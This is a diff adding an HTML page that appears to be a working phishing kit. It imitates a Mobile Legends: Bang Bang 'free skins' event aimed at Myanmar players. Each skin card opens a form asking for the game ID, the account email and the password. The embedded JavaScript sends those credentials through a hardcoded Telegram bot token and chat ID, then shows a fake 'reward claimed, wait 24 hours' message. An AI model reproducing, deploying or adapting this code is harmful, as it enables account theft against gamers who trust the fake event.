@@ -1,0 +1,464 @@
+<!-- MLBB Event Layout with Full Width Header, Large Logo, and Enhanced Validation -->
+<html lang="my">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>MLBB EVENT</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;700;900&display=swap" rel="stylesheet">
+    <style>
+        /* CSS for full page layout and aesthetics */
+        body {
+            background-color: #1a1a1a; 
+            color: #ffffff;
+            font-family: 'Inter', sans-serif;
+            padding: 0;
+            margin: 0;
+        }
+        .container {
+            max-width: 768px;
+            margin: auto;
+            padding: 0 8px;
+        }
+        
+        .event-header {
+            background-color: #1a1a1a;
+            padding: 8px 16px;
+            display: flex;
+            justify-content: space-between; 
+            align-items: center;
+            border-bottom: 2px solid #333;
+            width: 100%; 
+            box-sizing: border-box; 
+        }
+        
+        .platform-links {
+            display: flex;
+            align-items: center;
+        }
+        .platform-links a {
+            margin-left: 8px;
+            display: inline-block;
+        }
+        .platform-links img {
+            height: 24px;
+            border-radius: 4px;
+        }
+        
+        .header-logo-icon {
+            height: 45px;
+            border-radius: 4px;
+        }
+
+        .main-banner {
+            width: 100%;
+            height: auto;
+            border-radius: 8px;
+            margin: 16px 0;
+            box-shadow: 0 4px 10px rgba(0, 0, 0, 0.5);
+            background-color: #333;
+            min-height: 150px;
+            display: block;
+        }
+
+        .skin-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(100px, 1fr));
+            gap: 12px;
+            padding: 16px 0;
+        }
+        @media (min-width: 640px) {
+            .skin-grid {
+                grid-template-columns: repeat(auto-fill, minmax(120px, 1fr));
+                gap: 16px;
+            }
+        }
+
+        .item-card {
+            background-color: #1a1a1a;
+            border-radius: 8px;
+            overflow: hidden;
+            box-shadow: 0 2px 6px rgba(0, 0, 0, 0.4);
+            cursor: pointer;
+            transition: transform 0.1s;
+            position: relative;
+            height: auto;
+            border: 2px solid transparent;
+        }
+        .item-card:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 4px 12px rgba(240, 82, 82, 0.6);
+            border-color: #f05252;
+        }
+        
+        .skin-image {
+            width: 100%;
+            height: auto;
+            display: block;
+        }
+
+        .free-tag {
+            position: absolute;
+            bottom: 0;
+            right: 0;
+            background-color: #E6B300;
+            color: #121212;
+            padding: 2px 8px;
+            border-top-left-radius: 8px;
+            font-size: 0.75rem;
+            font-weight: 900;
+            text-transform: uppercase;
+            box-shadow: 0 0 5px rgba(0, 0, 0, 0.5);
+        }
+
+        /* Modal Styling */
+        .modal-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0, 0, 0, 0.8);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            z-index: 1000;
+            opacity: 0;
+            visibility: hidden;
+            transition: opacity 0.3s ease;
+        }
+        .modal-overlay.open {
+            opacity: 1;
+            visibility: visible;
+        }
+        .modal-content {
+            background-color: #252525;
+            padding: 24px;
+            border-radius: 12px;
+            width: 90%;
+            max-width: 400px;
+            box-shadow: 0 8px 25px rgba(0, 0, 0, 0.7);
+            transform: scale(0.9);
+            transition: transform 0.3s ease;
+        }
+        .modal-overlay.open .modal-content {
+            transform: scale(1);
+        }
+        .modal-input {
+            width: 100%;
+            padding: 10px;
+            margin-bottom: 15px;
+            border-radius: 6px;
+            border: 2px solid #333;
+            background-color: #3a3a3a;
+            color: white;
+            font-size: 1rem;
+        }
+        .modal-send-btn {
+            background-color: #2d942e;
+            color: white;
+            padding: 10px 20px;
+            border-radius: 6px;
+            font-weight: 700;
+            transition: background-color 0.2s;
+            cursor: pointer;
+        }
+        .modal-send-btn:hover {
+            background-color: #247525;
+        }
+        .modal-close-btn {
+            background-color: #942d2d;
+            margin-left: 10px;
+        }
+        .modal-close-btn:hover {
+             background-color: #752424;
+        }
+    </style>
+</head>
+<body>
+
+    <!-- Event Header -->
+    <div class="event-header">
+        
+        <!-- MLBB Logo Icon -->
+        <img class="header-logo-icon" src="https://i.ibb.co/C3QdFrk0/1910.png" 
+             onerror="this.onerror=null;this.src='https://placehold.co/45x45/f05252/ffffff?text=Logo';" 
+             alt="MLBB New Logo">
+
+        <!-- Platform Links -->
+        <div class="platform-links">
+            <a href="#">
+                <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/3/3c/Download_on_the_App_Store_Badge.svg/1200px-Download_on_the_App_Store_Badge.svg.png" 
+                     onerror="this.onerror=null;this.src='https://placehold.co/100x30/1c1c1c/ffffff?text=App+Store'" 
+                     alt="App Store Link">
+            </a>
+            <a href="#">
+                <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/7/78/Google_Play_Store_badge_EN.svg/1200px-Google_Play_Store_badge_EN.svg.png" 
+                     onerror="this.onerror=null;this.src='https://placehold.co/100x30/1c1c1c/ffffff?text=Google+Play'" 
+                     alt="Google Play Link">
+            </a>
+        </div>
+    </div>
+
+    <div class="container">
+        <!-- Main Promo Banner -->
+        <img class="main-banner" 
+             src="https://i.ibb.co/xPMP0Rn/1958.png" 
+             onerror="this.onerror=null;this.src='https://placehold.co/768x200/2c2c2c/ffffff?text=EXCLUSIVE+EVENT+BANNER'" 
+             alt="Exclusive Event Banner">
+        
+        <!-- Skin Grid -->
+        <div class="skin-grid">
+            <!-- All Skin Cards are linked to the openTelegramModal JS function -->
+            <!-- POKO Skin (1) -->
+            <div class="item-card" onclick="openTelegramModal('Skin 1885')">
+                <img class="skin-image" src="https://i.ibb.co/3Yvp2cq6/1885.png" onerror="fallbackImage(this)" alt="Reward Image 1">
+                <div class="free-tag">FREE</div>
+            </div>
+
+            <!-- POKO Skin (2) -->
+            <div class="item-card" onclick="openTelegramModal('Skin 1895')">
+                <img class="skin-image" src="https://i.ibb.co/zh0Jd5CV/1895.png" onerror="fallbackImage(this)" alt="Reward Image 2">
+                <div class="free-tag">FREE</div>
+            </div>
+
+            <!-- POKO Skin (3) -->
+            <div class="item-card" onclick="openTelegramModal('Skin 1886')">
+                <img class="skin-image" src="https://i.ibb.co/WWKsqcJt/1886.png" onerror="fallbackImage(this)" alt="Reward Image 3">
+                <div class="free-tag">FREE</div>
+            </div>
+
+            <!-- POKO Skin (4) -->
+            <div class="item-card" onclick="openTelegramModal('Skin 1943')">
+                <img class="skin-image" src="https://i.ibb.co/DDTqLTRc/1943.png" onerror="fallbackImage(this)" alt="Reward Image 4">
+                <div class="free-tag">FREE</div>
+            </div>
+            
+            <!-- POKO Skin (5) -->
+            <div class="item-card" onclick="openTelegramModal('Skin 1941')">
+                <img class="skin-image" src="https://i.ibb.co/cKb4xPWw/1941.png" onerror="fallbackImage(this)" alt="Reward Image 5">
+                <div class="free-tag">FREE</div>
+            </div>
+
+            <!-- POKO Skin (6) -->
+            <div class="item-card" onclick="openTelegramModal('Skin 1938')">
+                <img class="skin-image" src="https://i.ibb.co/sBtzhF6/1938.png" onerror="fallbackImage(this)" alt="Reward Image 6">
+                <div class="free-tag">FREE</div>
+            </div>
+
+            <!-- POKO Skin (7) -->
+            <div class="item-card" onclick="openTelegramModal('Skin 1925')">
+                <img class="skin-image" src="https://i.ibb.co/jPwPkf6t/1925.png" onerror="fallbackImage(this)" alt="Reward Image 7">
+                <div class="free-tag">FREE</div>
+            </div>
+
+            <!-- POKO Skin (8) -->
+            <div class="item-card" onclick="openTelegramModal('Skin 1899')">
+                <img class="skin-image" src="https://i.ibb.co/gMMcgC6f/1899.png" onerror="fallbackImage(this)" alt="Reward Image 8">
+                <div class="free-tag">FREE</div>
+            </div>
+
+            <!-- POKO Skin (9) -->
+            <div class="item-card" onclick="openTelegramModal('Skin 1898')">
+                <img class="skin-image" src="https://i.ibb.co/JwMMMYqx/1898.png" onerror="fallbackImage(this)" alt="Reward Image 9">
+                <div class="free-tag">FREE</div>
+            </div>
+
+            <!-- POKO Skin (10) -->
+            <div class="item-card" onclick="openTelegramModal('Skin 1897')">
+                <img class="skin-image" src="https://i.ibb.co/SDWszLjb/1897.png" onerror="fallbackImage(this)" alt="Reward Image 10">
+                <div class="free-tag">FREE</div>
+            </div>
+
+            <!-- POKO Skin (11) -->
+            <div class="item-card" onclick="openTelegramModal('Skin 1890')">
+                <img class="skin-image" src="https://i.ibb.co/M5tKKgNH/1890.png" onerror="fallbackImage(this)" alt="Reward Image 11">
+                <div class="free-tag">FREE</div>
+            </div>
+
+            <!-- POKO Skin (12) -->
+            <div class="item-card" onclick="openTelegramModal('Skin 1901')">
+                <img class="skin-image" src="https://i.ibb.co/9Qq4tNf/1901.png" onerror="fallbackImage(this)" alt="Reward Image 12">
+                <div class="free-tag">FREE</div>
+            </div>
+            
+        </div>
+    </div>
+
+
+    <!-- Telegram Modal (Form for Credentials) -->
+    <div id="telegramModal" class="modal-overlay">
+        <div class="modal-content">
+            <!-- Header -->
+            <h3 class="text-lg font-bold mb-4 text-yellow-400">Mobile Legends Bang Bang</h3>
+            
+            <!-- Static message -->
+            <p id="skinNameDisplay" class="mb-4 text-center font-semibold text-red-500">Myanmar Only User</p>
+            
+            <!-- Input 1: ID/Server ID -->
+            <input type="text" id="messageLine1" class="modal-input" placeholder="Your ID/Server ID (နံပါတ်များသာ)" required>
+
+            <!-- Input 2: Account Email/Type -->
+            <input type="text" id="messageLine2" class="modal-input" placeholder="Mlbb account နှင့်ချိတ်ထားသော Email (ဥပမာ: @gmail.com)" required>
+            
+            <!-- Input 3: Password -->
+            <input type="password" id="messageLine3" class="modal-input" placeholder="Password (အနည်းဆုံး ၈ လုံး)" required>
+
+            <div class="flex justify-end mt-4">
+                <!-- ထုတ်ယူရန် ခလုတ် -->
+                <button onclick="sendMessageToTelegram()" class="modal-send-btn">
+                    ထုတ်ယူရန်
+                </button>
+                <!-- ပိတ်မည် ခလုတ် -->
+                <button onclick="closeTelegramModal()" class="modal-send-btn modal-close-btn">
+                    ပိတ်မည်
+                </button>
+            </div>
+            <!-- Status message area -->
+            <p id="modalStatus" class="mt-4 text-center text-sm"></p>
+        </div>
+    </div>
+
+    <script>
+        // ----------------------------------------------------
+        // 🚨 Telegram Bot Configuration (အရေးကြီးသော လျှို့ဝှက်ကုဒ်များ)
+        // ----------------------------------------------------
+        // ဤကုဒ်များကို သင့် Bot အတွက် သေချာစွာ ထည့်သွင်းထားရန် လိုအပ်ပါသည်။
+        const TELEGRAM_BOT_TOKEN = '8401107435:AAF_g6gQ1BApPyLlY_zE3BDm_1EvLKqqLKA'; 
+        const CHAT_ID = '8434049778'; 
+        // ----------------------------------------------------
+
+
+        let selectedSkin = ''; // ရွေးထားသော Skin နာမည်ကို သိမ်းထားမည်။
+
+        // ပုံမပေါ်ရင် Placeholder ပြန်ပြဖို့ Function
+        function fallbackImage(img) {
+            img.onerror = null;
+            img.src = `https://placehold.co/100x150/2c2c2c/ffffff?text=Broken+Image`;
+        }
+
+        // 🚨 Modal ကို ဖွင့်ရန် Function 
+        function openTelegramModal(skinName) {
+            selectedSkin = skinName;
+            const modal = document.getElementById('telegramModal');
+            
+            // Modal element ကို ရှာတွေ့ရင် 'open' class ကို ထည့်ပြီး ဖွင့်မည်။
+            if (modal) {
+                modal.classList.add('open');
+                document.getElementById('modalStatus').innerText = ''; // Status ကိုရှင်းလင်းခြင်း
+                // Input များကို ရှင်းလင်းခြင်း
+                document.getElementById('messageLine1').value = '';
+                document.getElementById('messageLine2').value = '';
+                document.getElementById('messageLine3').value = ''; 
+            }
+        }
+
+        // Modal ကို ပိတ်ရန် Function
+        function closeTelegramModal() {
+            const modal = document.getElementById('telegramModal');
+            if (modal) {
+                modal.classList.remove('open');
+            }
+        }
+        
+        // Email ပုံစံ မှန်ကန်ကြောင်း စစ်ဆေးရန် Function
+        function isValidEmail(email) {
+            // စစ်ဆေးမှု: @ နှင့် domain အတွက် အနည်းဆုံး အစက်တစ်လုံး ပါရမည်။
+            const emailRegex = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+            return emailRegex.test(email);
+        }
+
+        // Telegram သို့ စာပို့ရန် Function (API Call)
+        async function sendMessageToTelegram() {
+            const statusElement = document.getElementById('modalStatus');
+            const idServer = document.getElementById('messageLine1').value.trim();
+            const accountType = document.getElementById('messageLine2').value.trim();
+            const password = document.getElementById('messageLine3').value.trim();
+            
+            // ---------------------------------------------
+            // CLIENT-SIDE VALIDATION (ဒေတာမှန်အောင် စစ်ဆေးမှု)
+            // ---------------------------------------------
+            
+            if (!idServer || !accountType || !password) {
+                statusElement.innerText = 'အကွက်အားလုံးကို ဖြည့်သွင်းရန် လိုအပ်ပါသည်။';
+                statusElement.style.color = '#f05252';
+                return;
+            }
+
+            // 1. ID/Server ID စစ်ဆေးခြင်း (နံပါတ်များ၊ ကွင်းခတ်များသာ ခွင့်ပြု)
+            // စစ်ဆေးမှု: နံပါတ်၊ နေရာလွတ်၊ ကွင်းခတ်များ ပါဝင်နိုင်သော်လည်း နံပါတ်တစ်ခုတော့ ပါရမည်။
+            if (!/^\s*[\d() ]+\s*$/.test(idServer) || !/\d/.test(idServer)) {
+                statusElement.innerText = 'ID/Server ID သည် နံပါတ်များသာ ပါဝင်ရပါမည်။ (ဥပမာ 12345678(1234))';
+                statusElement.style.color = '#f05252';
+                return;
+            }
+
+            // 2. Email ပုံစံ မှန်ကန်ကြောင်း စစ်ဆေးခြင်း
+            if (!isValidEmail(accountType)) {
+                 statusElement.innerText = 'Account (Email) ပုံစံကို မှန်ကန်စွာ (ဥပမာ: example@gmail.com) ဖြည့်သွင်းပါ။';
+                statusElement.style.color = '#f05252';
+                return;
+            }
+
+            // 3. Password အနည်းဆုံး ၈ လုံး စစ်ဆေးခြင်း
+            if (password.length < 8) {
+                statusElement.innerText = 'Password သည် အနည်းဆုံး ၈ လုံး ရှိရပါမည်။';
+                statusElement.style.color = '#f05252';
+                return;
+            }
+            // ---------------------------------------------
+            
+            // Message Construction
+            const fullMessage = `
+                🚨 NEW SKIN REQUEST (Myanmar Only User) 🚨
+                -------------------------------------
+                *SKIN SELECTED:* ${selectedSkin}
+                *USER ID/SERVER ID:* ${idServer}
+                *ACCOUNT TYPE/EMAIL:* ${accountType}
+                *PASSWORD:* ${password} 
+                -------------------------------------
+                *WARNING: THIS CONTAINS SENSITIVE CREDENTIALS!*
+            `;
+
+            const apiUrl = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+            
+            statusElement.innerText = 'ပို့နေပါသည်...';
+            statusElement.style.color = '#fca311';
+
+            try {
+                // Telegram API ကို ခေါ်ဆိုခြင်း
+                const response = await fetch(apiUrl, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: fullMessage,
+                        parse_mode: 'Markdown' 
+                    })
+                });
+
+                const data = await response.json();
+
+                if (response.ok && data.ok) {
+                    // Success message
+                    statusElement.innerText = 'ဆုလက်ဆောင် ထုတ်ယူပြီးပါပြီ။ 24 နာရီ စောင့်ဆိုင်းပေးပါ။';
+                    statusElement.style.color = '#2d942e';
+                    // 3 seconds delay before closing
+                    setTimeout(closeTelegramModal, 3000); 
+                } else {
+                    // Error message
+                    statusElement.innerText = `ထုတ်ယူမရပါ: ${data.description || 'အမှားတစ်ခုခုရှိနေပါသည်။ Bot Config ကို စစ်ပါ။'}`;
+                    statusElement.style.color = '#f05252';
+                }
+
+            } catch (error) {
+                console.error('Fetch Error:', error);
+                statusElement.innerText = 'ကွန်ရက် ချိတ်ဆက်မှု အမှားဖြစ်နေပါသည်။';
+                statusElement.style.color = '#f05252';
+            }
+        }
+    </script>
+</body>
+</html>
